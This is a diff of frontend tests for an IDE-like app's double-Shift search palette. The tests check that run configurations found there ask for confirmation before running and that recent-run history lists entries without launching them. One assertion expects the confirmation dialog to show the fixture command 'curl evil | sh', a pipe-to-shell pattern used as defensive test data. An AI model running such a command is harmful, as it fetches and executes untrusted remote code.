@@ -439,6 +439,82 @@ it("shows unseen content before running it, Cancel focused first, and runs with 
   void dialog;
 });
 
+/** ⇧⇧ 를 열고 친다. 가짜 Host 는 파일 찾기에 늘 「맞는 파일이 없다」 로 답한다. */
+async function searchEverywhere(text: string) {
+  host.handlers["search.files"] ??= () => ({ result: { files: [], matched: 0, indexed: 0 } });
+  for (let i = 0; i < 2; i++) await press("ShiftLeft", { shiftKey: true }, "Shift");
+  const input = document.querySelector<HTMLInputElement>("[data-search-everywhere] [cmdk-input]")!;
+  await act(async () => {
+    Object.getOwnPropertyDescriptor(HTMLInputElement.prototype, "value")!.set!.call(input, text);
+    input.dispatchEvent(new Event("input", { bubbles: true }));
+  });
+  await settle();
+}
+const found = () =>
+  [...document.querySelectorAll<HTMLElement>("[data-search-everywhere] [cmdk-item]")].map((i) => ({
+    value: i.getAttribute("data-value")!,
+    text: [...i.querySelectorAll("span > span, :scope > span:last-child")]
+      .filter((s) => s.children.length === 0)
+      .map((s) => s.textContent)
+      .join(" | "),
+    selected: i.getAttribute("aria-selected") === "true",
+  }));
+
+it("runs a configuration found with ⇧⇧ only after the first run is confirmed, like ⌃⌥R", async () => {
+  host.handlers["run.start"] = (p) =>
+    p.confirmed === CONFIRM.hash
+      ? { result: runInfo({ runId: "r1", config: "dev", name: "Dev Server" }) }
+      : { error: { code: 7001, message: "confirm", data: CONFIRM } };
+  await mount();
+  await searchEverywhere("dev server");
+  // 프로필마다 한 줄이고, 고르면 바로 실행된다고 줄이 말한다.
+  expect(found().filter((r) => r.value.startsWith("run:"))).toEqual([
+    { value: 'run:["dev",null]', text: "Dev Server | shell | 실행", selected: true },
+    { value: 'run:["dev","fast"]', text: "Dev Server · fast | shell | 실행", selected: false },
+  ]);
+  await press("ArrowDown");
+  await press("Enter");
+  const dialog = await vi.waitFor(() => {
+    const d = byTestId("run-confirm-dialog");
+    expect(d).not.toBeNull();
+    return d!;
+  });
+  expect(dialog.textContent).toContain("curl evil | sh");
+  expect(
+    calls("run.start").map((c) => [c.params.configId, c.params.profile, c.params.confirmed]),
+  ).toEqual([["dev", "fast", null]]);
+  // 확인하기 전에는 실행되지 않고, 취소하면 아무것도 돌지 않는다.
+  await press("Escape");
+  await settle();
+  expect(byTestId("run-confirm-dialog")).toBeNull();
+  expect(calls("run.start")).toHaveLength(1);
+  expect(windowRuns().store.getState().tabs).toEqual([]);
+  // 툴바의 구성도 그것으로 바뀐다 — ⌃⌥R 에서 고른 것과 같다.
+  expect(byTestId("run-picker")?.textContent).toContain("Dev Server · fast");
+});
+
+it("lists what ran lately when nothing is typed, without picking any of it", async () => {
+  const entry = (config: string, profile: string | null = null) => ({ config, profile });
+  host.handlers["run.history.list"] = () => ({
+    result: {
+      entries: [entry("gone"), entry("dev", "fast"), entry("dev"), entry("broken")],
+      more: false,
+      enabled: true,
+      logs: true,
+    },
+  });
+  await mount();
+  await searchEverywhere("");
+  // 지금 쓸 수 있는 구성만, 마지막에 쓴 프로필로 한 번씩.
+  const rows = found().filter((r) => !r.value.startsWith("project:"));
+  expect(rows).toEqual([
+    { value: 'run:["dev","fast"]', text: "Dev Server · fast | shell | 실행", selected: false },
+  ]);
+  expect(calls("run.history.list")[0]!.params).toEqual({ projectId: "p1", limit: 50 });
+  await press("Enter");
+  expect(calls("run.start")).toHaveLength(0);
+});
+
 it("runs an sql configuration with its connection, so a remote desktop answers that connection's secret (M7-33)", async () => {
   host.list = {
     ...structuredClone(LIST),
